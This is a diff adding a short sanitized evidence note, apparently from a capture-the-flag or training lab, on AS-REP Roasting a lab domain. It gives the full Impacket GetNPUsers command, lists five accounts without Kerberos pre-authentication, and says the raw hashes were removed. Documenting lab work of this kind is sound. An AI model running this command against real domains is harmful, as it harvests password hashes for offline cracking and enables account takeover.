@@ -1,0 +1,20 @@
+[Sanitized Evidence] AS-REP Roasting
+
+Tool: Impacket GetNPUsers
+
+Command:
+GetNPUsers.py thm.local/ -dc-ip 10.49.161.11 -usersfile realusers.txt -format hashcat -outputfile asrep.txt -no-pass
+
+Observed roastable accounts:
+- SHELLEY_BEARD
+- ISIAH_WALKER
+- QUEEN_GARNER
+- PHYLLIS_MCCOY
+- MAXINE_FREEMAN
+
+Result:
+The domain returned AS-REP material for multiple accounts, indicating Kerberos
+pre-authentication was disabled for those users.
+
+Sensitive material removed:
+- Raw $krb5asrep$ hash material
